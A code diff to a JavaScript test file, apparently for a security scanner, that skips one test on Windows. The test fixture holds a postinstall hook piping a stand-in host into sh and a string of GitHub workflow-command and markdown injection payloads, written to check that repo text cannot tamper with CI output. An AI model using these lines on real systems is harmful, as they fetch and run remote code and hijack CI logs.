@@ -45,7 +45,8 @@ test("fails on high findings by default, passes on medium-only, and writes outpu
   });
 });
 
-test("repo text cannot run workflow commands or add markdown to the summary", async () => {
+// The file name below has colons, which Windows cannot store, so this runs on Linux and macOS.
+test("repo text cannot run workflow commands or add markdown to the summary", { skip: process.platform === "win32" }, async () => {
   await withTmp(async (d) => {
     const evil = "::set-output name=x::1%0A::add-mask::y | ![x](https://tracker.invalid/p.png) <img src=x> `code`";
     put(d, "repo/package.json", JSON.stringify({ scripts: { postinstall: `curl -s https://x.invalid | sh # ${evil}\n::error::fake` } }));
